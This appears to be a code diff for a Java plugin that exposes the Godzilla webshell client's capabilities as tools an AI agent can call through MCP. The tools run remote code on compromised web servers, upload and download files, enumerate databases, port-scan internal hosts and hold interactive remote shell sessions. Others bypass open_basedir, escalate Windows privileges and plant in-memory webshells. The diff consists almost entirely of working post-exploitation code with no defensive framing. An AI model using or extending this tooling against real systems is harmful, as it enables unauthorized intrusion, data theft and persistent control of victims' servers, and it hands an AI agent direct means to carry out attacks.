+            Payload cached = payloadCache.remove(url);
+            sessionConfigs.remove(url);
+            terminateLocalRealCmdSessions(url);
+            closePayload(cached);
+        }
         return r > 0 ? "✓ 已删除记录: " + id + (url != null ? " (" + url + ")" : "") : "删除失败: " + id;
     }
 
@@ -1562,6 +1697,7 @@ public class GodzillaMcpServerPlugin implements Plugin {
 
     // ---------- 代码执行（PHP） ----------
     private String execCodeTool(JsonObject a) throws Exception {
+        final String url = requireParam(a, "targetUrl");
         final String code = requireParam(a, "code");
         return onTarget(a, p -> {
             final String lang = payloadLang(p);
@@ -1571,7 +1707,7 @@ public class GodzillaMcpServerPlugin implements Plugin {
                 }
                 util.http.ReqParameter rp = new util.http.ReqParameter();
                 rp.add("plugin_eval_code", code);
-                return new String(p.evalFunc("PHP_Eval_Code", "xxx", rp), StandardCharsets.UTF_8);
+                return decodeTargetResult(url, p.evalFunc("PHP_Eval_Code", "xxx", rp));
             }
             if ("asp".equals(lang)) {
                 if (!p.include("AEvalCode", readResBytes("/shells/plugins/asp/assets/evalCode.asp"))) {
@@ -1579,7 +1715,7 @@ public class GodzillaMcpServerPlugin implements Plugin {
                 }
                 util.http.ReqParameter rp = new util.http.ReqParameter();
                 rp.add("plugin_eval_code", code);
-                return new String(p.evalFunc("AEvalCode", "xxx", rp), StandardCharsets.UTF_8);
+                return decodeTargetResult(url, p.evalFunc("AEvalCode", "xxx", rp));
             }
             throw new Exception("exec_code 当前支持 PHP / ASP 载荷（当前: " + p.getClass().getSimpleName() + "）");
         });
@@ -1589,7 +1725,8 @@ public class GodzillaMcpServerPlugin implements Plugin {
     private String writeFileTool(JsonObject a) throws Exception {
         final String path = requireParam(a, "path");
         final String content = requireParam(a, "content");
-        return onTarget(a, p -> p.uploadFile(path, content.getBytes(StandardCharsets.UTF_8))
+        final byte[] encoded = core.Encoding.getEncoding(optString(a, "encoding", "UTF-8")).Encoding(content);
+        return onTarget(a, p -> p.uploadFile(path, encoded)
                 ? "✓ 写入成功: " + path : "✗ 写入失败: " + path);
     }
 
@@ -1597,32 +1734,43 @@ public class GodzillaMcpServerPlugin implements Plugin {
         final String remote = requireParam(a, "remotePath");
         final String local = requireParam(a, "localPath");
         return onTarget(a, p -> {
+            int size = p.getFileSize(remote);
+            if (size < 0) throw new Exception("获取远端文件大小失败: " + remote);
+            int chunk = Db.getSetingIntValue("oneceBigFileDownloadByteNum", 1024 * 1024);
+            int maxAttempts = Db.getSetingIntValue("bigFileErrorRetryNum", 5);
+            int requestSleep = Db.getSetingIntValue("bigFileSendRequestSleep", 521);
+            if (chunk <= 0 || maxAttempts <= 0 || requestSleep < 0) throw new Exception("大文件分块配置无效");
             java.io.File out = new java.io.File(local);
             if (out.getParentFile() != null && !out.getParentFile().exists()) out.getParentFile().mkdirs();
-            java.io.FileOutputStream fos = new java.io.FileOutputStream(out);
-            long total = 0;
-            try {
-                int size = p.getFileSize(remote);
-                if (size > 0) {
-                    int chunk = 512 * 1024;
-                    int pos = 0;
-                    while (pos < size) {
-                        byte[] buf = p.bigFileDownload(remote, pos, chunk);
-                        if (buf == null || buf.length == 0) break;
-                        fos.write(buf);
-                        total += buf.length;
-                        pos += buf.length;
+            int pos = 0;
+            int errorNum = 0;
+            try (java.io.FileOutputStream fos = new java.io.FileOutputStream(out)) {
+                while (pos < size) {
+                    byte[] buf;
+                    while (true) {
+                        Thread.sleep(requestSleep);
+                        try {
+                            buf = p.bigFileDownload(remote, pos, chunk);
+                            if (buf == null) throw new Exception("bigFileDownload 返回 null");
+                            break;
+                        } catch (Exception e) {
+                            errorNum++;
+                            if (errorNum >= maxAttempts) {
+                                throw new Exception("分块下载失败 @" + pos + "，累计异常 " + errorNum + " 次", e);
+                            }
+                            Thread.sleep(500);
+                        }
                     }
-                } else {
-                    byte[] buf = p.downloadFile(remote);
-                    if (buf == null) throw new Exception("下载失败（文件不存在？）: " + remote);
+                    if (buf.length != chunk && buf.length + pos != size) {
+                        throw new Exception("分块下载长度不符 @" + pos + ": 期望 " +
+                                Math.min(chunk, size - pos) + "，实际 " + buf.length);
+                    }
                     fos.write(buf);
-                    total = buf.length;
+                    pos += buf.length;
                 }
-            } finally {
-                fos.close();
             }
-            return "✓ 已下载: " + remote + " -> " + out.getAbsolutePath() + " (" + total + " bytes)";
+            if (pos != size) throw new Exception("下载不完整: " + pos + "/" + size + " bytes");
+            return "✓ 已下载: " + remote + " -> " + out.getAbsolutePath() + " (" + pos + " bytes)";
         });
     }
 
@@ -1677,46 +1825,83 @@ public class GodzillaMcpServerPlugin implements Plugin {
         final String local = requireParam(a, "localPath");
         final String remote = requireParam(a, "remotePath");
         return onTarget(a, p -> {
-            byte[] all = java.nio.file.Files.readAllBytes(java.nio.file.Paths.get(local));
-            int chunk = 512 * 1024;
-            int pos = 0;
-            while (pos < all.length) {
-                int len = Math.min(chunk, all.length - pos);
-                byte[] part = java.util.Arrays.copyOfRange(all, pos, pos + len);
-                String r = p.bigFileUpload(remote, pos, part);
-                if (r != null && !r.trim().isEmpty() && !"ok".equalsIgnoreCase(r.trim())) {
-                    throw new Exception("分块上传失败 @" + pos + ": " + r);
-                }
-                pos += len;
+            java.io.File input = new java.io.File(local);
+            if (!input.isFile()) throw new Exception("本地文件不存在: " + local);
+            if (input.length() == 0) {
+                if (!p.uploadFile(remote, new byte[0])) throw new Exception("空文件上传失败: " + remote);
+                return "✓ 上传完成: " + local + " -> " + remote + " (0 bytes)";
             }
-            p.bigFileUpload(remote, -1, new byte[0]);
-            return "✓ 上传完成: " + local + " -> " + remote + " (" + all.length + " bytes)";
+            if (input.length() > Integer.MAX_VALUE) throw new Exception("原生分块接口不支持超过 2 GiB 的文件");
+            int chunk = Db.getSetingIntValue("oneceBigFileUploadByteNum", 1024 * 1024);
+            int maxAttempts = Db.getSetingIntValue("bigFileErrorRetryNum", 5);
+            int requestSleep = Db.getSetingIntValue("bigFileSendRequestSleep", 521);
+            if (chunk <= 0 || maxAttempts <= 0 || requestSleep < 0) throw new Exception("大文件分块配置无效");
+            int pos = 0;
+            try (java.io.FileInputStream in = new java.io.FileInputStream(input)) {
+                byte[] buffer = new byte[chunk];
+                int readLen;
+                while ((readLen = in.read(buffer)) != -1) {
+                    byte[] part = java.util.Arrays.copyOf(buffer, readLen);
+                    int errorNum = 0;
+                    while (true) {
+                        Thread.sleep(requestSleep);
+                        String flag;
+                        try {
+                            flag = p.bigFileUpload(remote, pos, part);
+                        } catch (Exception e) {
+                            errorNum++;
+                            if (errorNum >= maxAttempts) {
+                                throw new Exception("分块上传异常 @" + pos + "，重试 " + errorNum + " 次后失败", e);
+                            }
+                            Thread.sleep(500);
+                            continue;
+                        }
+                        if (!"ok".equals(flag)) {
+                            throw new Exception("分块上传失败 @" + pos + ": " + flag);
+                        }
+                        pos += readLen;
+                        break;
+                    }
+                }
+            }
+            return "✓ 上传完成: " + local + " -> " + remote + " (" + pos + " bytes)";
         });
     }
 
     // ---------- 数据库 ----------
     private String listDatabasesTool(JsonObject a) throws Exception {
-        final String dbType = optString(a, "dbType", "mysql");
+        final String dbType = normalizeDbType(requireParam(a, "dbType"));
         final String host = requireParam(a, "host");
-        final int port = optInt(a, "port", 3306);
-        final String username = optString(a, "username", "root");
+        final int port = a.get("port").getAsInt();
+        final String username = requireParam(a, "username");
         final String password = optString(a, "password", "");
-        String q;
-        if ("mysql".equalsIgnoreCase(dbType)) q = "SHOW DATABASES";
-        else if ("mssql".equalsIgnoreCase(dbType) || "sqlserver".equalsIgnoreCase(dbType)) q = "SELECT name FROM sys.databases";
-        else if ("oracle".equalsIgnoreCase(dbType)) q = "SELECT username FROM all_users";
-        else if ("postgresql".equalsIgnoreCase(dbType)) q = "SELECT datname FROM pg_database";
-        else q = "SELECT 1";
-        final String query = q;
-        return onTarget(a, p -> p.execSql(dbType, host, port, username, password, "select", null, query));
+        final String dbCharset = optString(a, "dbCharset", "UTF-8");
+        final String query;
+        switch (dbType) {
+            case "mysql": query = "SHOW DATABASES"; break;
+            case "sqlserver": query = "SELECT name FROM  master..sysdatabases"; break;
+            case "oracle": query = "SELECT USERNAME FROM ALL_USERS ORDER BY 1"; break;
+            case "postgresql": query = "SELECT datname FROM pg_database where datistemplate='f'"; break;
+            case "sqlite": query = "SELECT 'main'"; break;
+            default: throw new Exception("不支持的 dbType: " + dbType);
+        }
+        return onTarget(a, p -> {
+            if (!java.util.Arrays.asList(p.getAllDatabaseType()).contains(dbType)) {
+                throw new Exception("当前 Payload 不支持数据库类型: " + dbType);
+            }
+            java.util.Map<String, String> options = new java.util.HashMap<>();
+            options.put("dbCharset", dbCharset);
+            return p.execSql(dbType, host, port, username, password, "select", options, query);
+        });
     }
 
     private String enumDatabaseConnTool(JsonObject a) throws Exception {
+        final String url = requireParam(a, "targetUrl");
         return onTarget(a, p -> {
             if (!p.include("plugin.ShellDriver", readResBytes("/shells/plugins/java/assets/ShellDriver.classs"))) {
                 throw new Exception("ShellDriver 插件加载失败");
             }
-            return new String(p.evalFunc("plugin.ShellDriver", "run", new util.http.ReqParameter()), StandardCharsets.UTF_8);
+            return decodeTargetResult(url, p.evalFunc("plugin.ShellDriver", "run", new util.http.ReqParameter()));
         });
     }
 
@@ -1743,22 +1928,28 @@ public class GodzillaMcpServerPlugin implements Plugin {
             if (!p.include(className, readResBytes(assetPath))) {
                 throw new Exception("端口扫描插件加载失败");
             }
-            util.http.ReqParameter rp = new util.http.ReqParameter();
-            rp.add("ip", host);
-            rp.add("ports", ports);
-            String result = new String(p.evalFunc(className, "run", rp), StandardCharsets.UTF_8);
+            java.util.LinkedList<String> hosts = util.functions.stringToIps(host);
+            if (hosts.isEmpty()) throw new Exception("未解析到有效目标 IP: " + host);
             JsonArray arr = new JsonArray();
-            for (String line : result.split("\n")) {
-                String[] cols = line.split("\t");
-                if (cols.length >= 3) {
-                    JsonObject o = new JsonObject();
-                    o.addProperty("ip", cols[0].trim());
-                    try { o.addProperty("port", Integer.parseInt(cols[1].trim())); } catch (Exception e) { o.addProperty("port", cols[1].trim()); }
-                    o.addProperty("open", "1".equals(cols[2].trim()));
-                    arr.add(o);
+            StringBuilder rawResults = new StringBuilder();
+            for (String ip : hosts) {
+                util.http.ReqParameter rp = new util.http.ReqParameter();
+                rp.add("ip", ip);
+                rp.add("ports", ports);
+                String result = new String(p.evalFunc(className, "run", rp), StandardCharsets.UTF_8);
+                rawResults.append(result);
+                for (String line : result.split("\n")) {
+                    String[] cols = line.split("\t");
+                    if (cols.length >= 3) {
+                        JsonObject o = new JsonObject();
+                        o.addProperty("ip", cols[0].trim());
+                        try { o.addProperty("port", Integer.parseInt(cols[1].trim())); } catch (Exception e) { o.addProperty("port", cols[1].trim()); }
+                        o.addProperty("open", "1".equals(cols[2].trim()));
+                        arr.add(o);
+                    }
                 }
             }
-            if (arr.size() == 0) return "原始结果:\n" + result;
+            if (arr.size() == 0) return "原始结果:\n" + rawResults.toString();
             return arr.toString();
         });
     }
@@ -1857,6 +2048,9 @@ public class GodzillaMcpServerPlugin implements Plugin {
         final String action = requireParam(a, "action");
         final String src = requireParam(a, "src");
         final String dest = requireParam(a, "dest");
+        if (!"zip".equalsIgnoreCase(action) && !"unzip".equalsIgnoreCase(action)) {
+            throw new Exception("action 仅支持 zip/unzip");
+        }
         return onTarget(a, p -> {
             final String lang = payloadLang(p);
             final String className;
@@ -1957,14 +2151,27 @@ public class GodzillaMcpServerPlugin implements Plugin {
             rp.add("scanPath", scanPath);
             String raw = new String(p.evalFunc("WebShellScan", "run", rp), StandardCharsets.UTF_8);
             JsonArray arr = new JsonArray();
+            JsonArray errors = new JsonArray();
+            java.util.Set<String> seen = new java.util.LinkedHashSet<>();
             for (String line : raw.split("\n")) {
+                if (line.trim().isEmpty()) continue;
                 String[] cols = line.split("\t");
-                if (cols.length < 3) continue;
+                if (cols.length < 3) {
+                    errors.add(line);
+                    continue;
+                }
+                if (!seen.add(line)) continue;
                 JsonObject o = new JsonObject();
                 o.addProperty("file", b64d(cols[0]));
                 o.addProperty("line", b64d(cols[1]));
                 o.addProperty("code", b64d(cols[2]));
                 arr.add(o);
+            }
+            if (errors.size() > 0) {
+                JsonObject result = new JsonObject();
+                result.add("results", arr);
+                result.add("errors", errors);
+                return result.toString();
             }
             if (arr.size() == 0) return "未发现可疑 Webshell 特征（扫描路径: " + (scanPath.isEmpty() ? "." : scanPath) + "）";
             return arr.toString();
@@ -1979,6 +2186,7 @@ public class GodzillaMcpServerPlugin implements Plugin {
                 throw new Exception("ByPassOpenBasedir 插件加载失败");
             }
             String res = new String(p.evalFunc("plugin.ByPassOpenBasedir", "run", new util.http.ReqParameter()), StandardCharsets.UTF_8);
+            if (!"ok".equals(res)) return "✗ bypass_open_basedir 执行失败，原始返回:\n" + res;
             return res + "\n(bypass_open_basedir 标志已写入会话，后续文件操作自动绕过 open_basedir)";
         });
     }
@@ -2139,16 +2347,140 @@ public class GodzillaMcpServerPlugin implements Plugin {
 
     // ---------- real_cmd 虚拟终端会话（PHP / Java） ----------
     private static final ConcurrentHashMap<String, RealCmdSession> realCmdSessions = new ConcurrentHashMap<>();
+    private static final ConcurrentHashMap<String, String> realCmdReservations = new ConcurrentHashMap<>();
 
     private static final class RealCmdSession {
         final String url;
         final String className;
+        final Payload payload;
+        final core.Encoding encoding;
+        final java.nio.charset.CharsetDecoder decoder;
+        final Object requestLock = new Object();
+        final Object outputLock = new Object();
+        final ByteArrayOutputStream pendingOutput = new ByteArrayOutputStream();
+        volatile boolean running = true;
         volatile boolean terminated = false;
-        volatile String startResponse = null;
+        volatile boolean stopRequested = false;
+        volatile String terminalReason = "";
+        volatile int consecutiveErrors = 0;
 
-        RealCmdSession(String url, String className) {
+        RealCmdSession(String url, String className, Payload payload) {
             this.url = url;
             this.className = className;
+            this.payload = payload;
+            ShellEntity config = sessionConfigs.get(url);
+            this.encoding = config != null ? config.getEncodingModule() : core.Encoding.getEncoding("UTF-8");
+            this.decoder = java.nio.charset.Charset.forName(this.encoding.getCharsetString()).newDecoder()
+                    .onMalformedInput(java.nio.charset.CodingErrorAction.REPLACE)
+                    .onUnmappableCharacter(java.nio.charset.CodingErrorAction.REPLACE);
+        }
+    }
+
+    private static void appendRealCmdOutput(RealCmdSession s, byte[] data, int offset, int length) {
+        if (length <= 0) return;
+        synchronized (s.outputLock) {
+            s.pendingOutput.write(data, offset, length);
+            s.outputLock.notifyAll();
+        }
+    }
+
+    private static void terminateRealCmd(RealCmdSession s, String reason) {
+        s.running = false;
+        s.terminated = true;
+        s.terminalReason = reason == null ? "" : reason;
+        synchronized (s.outputLock) {
+            s.outputLock.notifyAll();
+        }
+    }
+
+    private static void handleRealCmdResponse(RealCmdSession s, byte[] res) {
+        if (res == null) return;
+        if (res.length == 0) {
+            terminateRealCmd(s, "远端连接已关闭");
+            return;
+        }
+        if (res[0] == 5) {
+            appendRealCmdOutput(s, res, 1, res.length - 1);
+            return;
+        }
+        appendRealCmdOutput(s, res, 0, res.length);
+        terminateRealCmd(s, "远端会话已结束");
+    }
+
+    private static byte[] sendRealCmd(RealCmdSession s, String action, byte[] data) throws Exception {
+        util.http.ReqParameter rp = new util.http.ReqParameter();
+        rp.add("action", action);
+        if (data != null) rp.add("processWriteData", data);
+        synchronized (s.requestLock) {
+            try {
+                byte[] result = s.payload.evalFunc(s.className, "realCmd", rp);
+                s.consecutiveErrors = 0;
+                if (!"stop".equals(action)) handleRealCmdResponse(s, result);
+                return result;
+            } catch (Exception e) {
+                s.consecutiveErrors++;
+                if (s.consecutiveErrors > 10) terminateRealCmd(s, "连续请求异常超过 10 次");
+                throw e;
+            }
+        }
+    }
+
+    private static String drainRealCmdText(RealCmdSession s, boolean end) {
+        synchronized (s.outputLock) {
+            byte[] bytes = s.pendingOutput.toByteArray();
+            if (bytes.length == 0) return "";
+            java.nio.ByteBuffer input = java.nio.ByteBuffer.wrap(bytes);
+            java.nio.CharBuffer output = java.nio.CharBuffer.allocate(
+                    Math.max(1, (int) Math.ceil(bytes.length * s.decoder.maxCharsPerByte())));
+            s.decoder.decode(input, output, end);
+            if (end) s.decoder.flush(output);
+            int consumed = input.position();
+            s.pendingOutput.reset();
+            s.pendingOutput.write(bytes, consumed, bytes.length - consumed);
+            return new String(output.array(), 0, output.position());
+        }
+    }
+
+    private static void startRealCmdPolling(final RealCmdSession s, final String sid) {
+        Thread poll = new Thread(() -> {
+            try {
+                while (s.running) {
+                    Thread.sleep(1000);
+                    if (!s.running) break;
+                    try {
+                        sendRealCmd(s, "getResult", null);
+                    } catch (Exception ignored) {
+                        // sendRealCmd 已累计连续异常；超过 10 次会终止会话， transient 错误继续保活。
+                    }
+                }
+            } catch (InterruptedException e) {
+                Thread.currentThread().interrupt();
+            } catch (Throwable t) {
+                if (s.terminated) return;
+                terminateRealCmd(s, "保活轮询异常: " + McpHandler.stringifyError(t));
+            }
+        }, "gz-real-cmd-" + sid);
+        poll.setDaemon(true);
+        poll.start();
+    }
+
+    private static void releaseRealCmdSession(String sid, RealCmdSession s) {
+        if (s != null) {
+            realCmdSessions.remove(sid, s);
+            realCmdReservations.remove(s.url, sid);
+        } else {
+            realCmdSessions.remove(sid);
+        }
+    }
+
+    private static void terminateLocalRealCmdSessions(String url) {
+        for (java.util.Map.Entry<String, RealCmdSession> entry : realCmdSessions.entrySet()) {
+            if (url == null || url.equals(entry.getValue().url)) {
+                RealCmdSession s = entry.getValue();
+                s.stopRequested = true;
+                terminateRealCmd(s, "本地连接已关闭");
+                releaseRealCmdSession(entry.getKey(), s);
+            }
         }
     }
 
@@ -2156,6 +2488,11 @@ public class GodzillaMcpServerPlugin implements Plugin {
         final String action = requireParam(a, "action");
         if ("start".equals(action)) {
             final String url = requireParam(a, "targetUrl");
+            final String sid = java.util.UUID.randomUUID().toString().replace("-", "").substring(0, 12);
+            if (realCmdReservations.putIfAbsent(url, sid) != null) {
+                throw new Exception("该目标已有 real_cmd 会话，请先 stop 并读取剩余输出");
+            }
+            try {
             final Payload p = getOrInitPayload(url);
             final String lang = payloadLang(p);
             final String className;
@@ -2176,7 +2513,7 @@ public class GodzillaMcpServerPlugin implements Plugin {
                 throw new Exception("RealCmd 插件加载失败");
             }
             final String cmdLine = optString(a, "cmd", p.isWindows() ? "cmd.exe" : "/bin/sh");
-            final int sleepMs = Math.max(300, optInt(a, "sleepMs", 1500));
+            final int sleepMs = Math.max(0, optInt(a, "sleepMs", 1500));
             final util.http.ReqParameter rp = new util.http.ReqParameter();
             rp.add("action", "start");
             rp.add("cmdLine", cmdLine.getBytes(StandardCharsets.UTF_8));
@@ -2192,106 +2529,110 @@ public class GodzillaMcpServerPlugin implements Plugin {
                     rp.add("executableArgs", exeArgs[1].getBytes(StandardCharsets.UTF_8));
                 }
             }
-            final String sid = java.util.UUID.randomUUID().toString().replace("-", "").substring(0, 12);
-            final RealCmdSession session = new RealCmdSession(url, className);
-            Thread t = new Thread(() -> {
-                try {
-                    byte[] res = p.evalFunc(className, "realCmd", rp);
-                    session.startResponse = res == null ? "" : new String(res, StandardCharsets.UTF_8).trim();
-                } catch (Throwable e) {
-                    session.startResponse = "start error: " + McpHandler.stringifyError(e);
+            final RealCmdSession session = new RealCmdSession(url, className, p);
+            if ("php".equals(lang)) {
+                realCmdSessions.put(sid, session);
+                Thread starter = new Thread(() -> {
+                    try {
+                        byte[] res = p.evalFunc(className, "realCmd", rp);
+                        String text = decodeTargetResult(url, res);
+                        String startResponse = text == null ? "" : text.trim();
+                        if (!session.stopRequested && res != null && !"ok".equals(startResponse)) {
+                            handleRealCmdResponse(session, res);
+                        }
+                    } catch (Throwable e) {
+                        terminateRealCmd(session, "start error: " + McpHandler.stringifyError(e));
+                    }
+                }, "gz-real-cmd-start-" + sid);
+                starter.setDaemon(true);
+                starter.start();
+                Thread.sleep(sleepMs);
+                if (session.terminated) {
+                    String finalOutput = drainRealCmdText(session, true);
+                    releaseRealCmdSession(sid, session);
+                    return "✗ real_cmd 启动失败: " + session.terminalReason
+                            + (finalOutput.isEmpty() ? "" : "\n" + finalOutput);
                 }
-            });
-            t.setDaemon(true);
-            t.start();
-            realCmdSessions.put(sid, session);
-            Thread.sleep(sleepMs);
-            String sr = session.startResponse;
-            if (sr != null && sr.length() > 0 && !"ok".equals(sr) && !sr.contains("dead")) {
-                realCmdSessions.remove(sid);
-                return "✗ real_cmd 启动异常: " + sr;
+            } else {
+                byte[] res = p.evalFunc(className, "realCmd", rp);
+                String text = decodeTargetResult(url, res);
+                if (text == null || !"ok".equals(text.trim())) {
+                    throw new Exception("real_cmd 启动失败: " + text);
+                }
+                realCmdSessions.put(sid, session);
             }
+            startRealCmdPolling(session, sid);
             return "✓ real_cmd 会话已建立\nsessionId: " + sid + "\ncmdLine: " + cmdLine
-                    + "\n用法: write 发送命令（data 建议带结尾换行），read 拉取输出，stop 结束会话";
+                    + "\n后台保活: 1000ms\n用法: write 发送命令（data 建议带结尾换行），read 拉取输出，stop 结束会话";
+            } catch (Exception e) {
+                realCmdSessions.remove(sid);
+                realCmdReservations.remove(url, sid);
+                throw e;
+            }
         }
         if ("write".equals(action)) {
             final String sid = requireParam(a, "sessionId");
             final String data = requireParam(a, "data");
             RealCmdSession s = realCmdSessions.get(sid);
             if (s == null) throw new Exception("未知 sessionId: " + sid + "（可用 real_cmd action=list 查看）");
-            util.http.ReqParameter rp = new util.http.ReqParameter();
-            rp.add("action", "processWriteData");
-            rp.add("processWriteData", data.getBytes(StandardCharsets.UTF_8));
-            synchronized (s) {
-                byte[] res = getOrInitPayload(s.url).evalFunc(s.className, "realCmd", rp);
-                String out = decodeRealCmdResult(res);
-                if (out.contains("The process is dead")) {
-                    s.terminated = true;
-                    realCmdSessions.remove(sid);
-                }
-                return "sessionId: " + sid + "\n" + (out.isEmpty() ? "(无输出)" : out) + (s.terminated ? "\n[会话已结束]" : "");
-            }
+            if (!s.running || s.terminated) throw new Exception("real_cmd 会话已结束: " + s.terminalReason);
+            sendRealCmd(s, "processWriteData", s.encoding.Encoding(data));
+            String out = drainRealCmdText(s, s.terminated);
+            if (s.terminated) releaseRealCmdSession(sid, s);
+            return "sessionId: " + sid + "\n" + (out.isEmpty() ? "(无输出)" : out)
+                    + (s.terminated ? "\n[会话已结束] " + s.terminalReason : "");
         }
         if ("read".equals(action)) {
             final String sid = requireParam(a, "sessionId");
-            final int timeoutMs = Math.max(200, optInt(a, "timeoutMs", 2000));
+            final int timeoutMs = Math.max(0, optInt(a, "timeoutMs", 2000));
             RealCmdSession s = realCmdSessions.get(sid);
             if (s == null) throw new Exception("未知 sessionId: " + sid + "（可用 real_cmd action=list 查看）");
             long deadline = System.currentTimeMillis() + timeoutMs;
-            StringBuilder out = new StringBuilder();
-            while (System.currentTimeMillis() < deadline) {
-                util.http.ReqParameter rp = new util.http.ReqParameter();
-                rp.add("action", "getResult");
-                byte[] res;
-                synchronized (s) {
-                    res = getOrInitPayload(s.url).evalFunc(s.className, "realCmd", rp);
+            synchronized (s.outputLock) {
+                while (s.pendingOutput.size() == 0 && !s.terminated) {
+                    long remaining = deadline - System.currentTimeMillis();
+                    if (remaining <= 0) break;
+                    s.outputLock.wait(remaining);
                 }
-                String chunk = decodeRealCmdResult(res);
-                if (chunk.contains("The process is dead")) {
-                    s.terminated = true;
-                    String cleaned = chunk.replace("The process is dead", "");
-                    if (!cleaned.isEmpty()) out.append(cleaned);
-                    break;
-                }
-                if (!chunk.isEmpty()) {
-                    out.append(chunk);
-                    break;
-                }
-                Thread.sleep(250);
             }
-            if (s.terminated) realCmdSessions.remove(sid);
-            return "sessionId: " + sid + "\n" + (out.length() == 0 ? "(无新输出)" : out.toString()) + (s.terminated ? "\n[会话已结束]" : "");
+            String out = drainRealCmdText(s, s.terminated);
+            if (s.terminated) releaseRealCmdSession(sid, s);
+            return "sessionId: " + sid + "\n" + (out.isEmpty() ? "(无新输出)" : out)
+                    + (s.terminated ? "\n[会话已结束] " + s.terminalReason : "");
         }
         if ("stop".equals(action)) {
             final String sid = requireParam(a, "sessionId");
             RealCmdSession s = realCmdSessions.get(sid);
             if (s == null) throw new Exception("未知 sessionId: " + sid + "（可用 real_cmd action=list 查看）");
-            util.http.ReqParameter rp = new util.http.ReqParameter();
-            rp.add("action", "stop");
-            String out;
-            synchronized (s) {
-                byte[] res = getOrInitPayload(s.url).evalFunc(s.className, "realCmd", rp);
-                out = res == null ? "" : new String(res, StandardCharsets.UTF_8).trim();
+            s.stopRequested = true;
+            s.running = false;
+            byte[] res;
+            try {
+                res = sendRealCmd(s, "stop", null);
+            } catch (Exception e) {
+                terminateRealCmd(s, "停止请求异常: " + McpHandler.stringifyError(e));
+                throw e;
             }
-            realCmdSessions.remove(sid);
-            return "✓ real_cmd 已停止 (sessionId: " + sid + ")" + (out.isEmpty() || "ok".equals(out) ? "" : " " + out);
+            String remote = decodeTargetResult(s.url, res);
+            if (remote != null) remote = remote.trim();
+            terminateRealCmd(s, "本地停止");
+            String out = drainRealCmdText(s, true);
+            releaseRealCmdSession(sid, s);
+            return "✓ real_cmd 已停止 (sessionId: " + sid + ")"
+                    + (out.isEmpty() ? "" : "\n" + out)
+                    + (remote == null || remote.isEmpty() || "ok".equals(remote) ? "" : "\n" + remote);
         }
         if ("list".equals(action)) {
             if (realCmdSessions.isEmpty()) return "(无 real_cmd 会话)";
             StringBuilder sb = new StringBuilder();
             for (String k : realCmdSessions.keySet()) {
                 RealCmdSession s = realCmdSessions.get(k);
-                sb.append(k).append("  ").append(s.url).append(s.terminated ? "  [已结束]" : "  [运行中]").append("\n");
+                sb.append(k).append("  ").append(s.url).append(s.terminated ? "  [已结束]" : "  [运行中]")
+                        .append("  [缓冲 ").append(s.pendingOutput.size()).append(" 字节]\n");
             }
             return sb.toString();
         }
         throw new Exception("未知 action: " + action + "（可选 start/write/read/stop/list）");
-    }
-
-    private static String decodeRealCmdResult(byte[] res) {
-        if (res == null || res.length == 0) return "";
-        if (res[0] == 5) return new String(res, 1, res.length - 1, StandardCharsets.UTF_8);
-        return new String(res, StandardCharsets.UTF_8);
     }
 
     // ---------- Windows / .NET（C#）工具 ----------
@@ -2382,7 +2723,7 @@ public class GodzillaMcpServerPlugin implements Plugin {
         final String hex = optString(a, "hex", null);
         final String filePath = optString(a, "filePath", null);
         final String commandOpt = optString(a, "command", null);
-        final int readWait = optInt(a, "readWaitMs", 6000);
+        final int readWait = optInt(a, "readWaitMs", 0);
         return onTarget(a, p -> {
             byte[] sc;
             if (hex != null && !hex.trim().isEmpty()) {
@@ -2403,7 +2744,8 @@ public class GodzillaMcpServerPlugin implements Plugin {
 
     private String windowsPrivescTool(JsonObject a) throws Exception {
         final String variant = optString(a, "variant", "bad").toLowerCase();
-        final String cmd = optString(a, "cmd", "whoami");
+        final String defaultCmd = ("bad".equals(variant) || "efs".equals(variant)) ? "cmd /c whoami" : "whoami";
+        final String cmd = optString(a, "cmd", defaultCmd);
         final String clsid = optString(a, "clsid", "4991D34B-80A1-4291-83B6-3328366B9097");
         return onTarget(a, p -> {
             if (!"csharp".equals(payloadLang(p))) {
@@ -2451,9 +2793,10 @@ public class GodzillaMcpServerPlugin implements Plugin {
     }
 
     private String csharpMemoryShellTool(JsonObject a) throws Exception {
-        final String password = requireParam(a, "password");
-        final String keyRaw = requireParam(a, "key");
         final String action = optString(a, "action", "add");
+        final boolean isAdd = "add".equals(action) || "addShell".equals(action);
+        final String password = isAdd ? requireParam(a, "password") : null;
+        final String keyRaw = isAdd ? requireParam(a, "key") : null;
         return onTarget(a, p -> {
             if (!"csharp".equals(payloadLang(p))) {
                 throw new Exception("csharp_memory_shell 仅支持 C# 载荷（当前: " + p.getClass().getSimpleName() + "）");
@@ -2483,34 +2826,37 @@ public class GodzillaMcpServerPlugin implements Plugin {
     }
 
     private Payload getOrInitPayload(String url) throws Exception {
-            if (payloadCache.containsKey(url)) {
-                log("[MCP] 使用缓存 Payload: " + url);
-                return payloadCache.get(url);
+            Payload cached = payloadCache.get(url);
+            if (cached != null) {
+                try {
+                    if (cached.test()) {
+                        log("[MCP] 缓存 Payload 探活成功: " + url);
+                        return cached;
+                    }
+                    log("[MCP] 缓存 Payload 探活返回失败，重建会话: " + url);
+                } catch (Throwable t) {
+                    log("[MCP] 缓存 Payload 探活异常，重建会话: " + McpHandler.stringifyError(t));
+                }
+                payloadCache.remove(url, cached);
             }
 
-            // v1.3.0: 无数据库依赖的会话凭据原位重建（用于重试/缓存失效场景）
-            String[] cred = sessionCreds.get(url);
-            if (cred != null) {
-                log("[MCP] 缓存缺失，使用会话凭据重建 Payload: " + url);
+            // 无数据库依赖的完整配置原位重建（用于重试/缓存失效场景）
+            ShellEntity config = sessionConfigs.get(url);
+            if (config != null) {
+                log("[MCP] 缓存缺失，使用缓存连接配置重建 Payload: " + url);
                 try {
-                    ShellEntity rebuilt = new ShellEntity();
-                    rebuilt.setUrl(url);
-                    rebuilt.setPassword(cred[0]);
-                    rebuilt.setSecretKey(cred[1]);
-                    rebuilt.setPayload(cred[2]);
-                    rebuilt.setCryption(cred[3]);
-                    rebuilt.setEncoding("UTF-8");
+                    ShellEntity rebuilt = copyShellConfig(config);
                     if (rebuilt.initShellOpertion()) {
                         Payload rebuiltPayload = rebuilt.getPayloadModule();
                         if (rebuiltPayload != null) {
                             payloadCache.put(url, rebuiltPayload);
-                            log("[MCP] 会话凭据重建成功: " + url);
+                            log("[MCP] 连接配置重建成功: " + url);
                             return rebuiltPayload;
                         }
                     }
-                    log("[MCP] 会话凭据重建失败，回退数据库查找");
+                    log("[MCP] 连接配置重建失败，回退数据库查找");
                 } catch (Throwable t) {
-                    log("[MCP] 会话凭据重建异常: " + McpHandler.stringifyError(t));
+                    log("[MCP] 连接配置重建异常: " + McpHandler.stringifyError(t));
                 }
             }
 
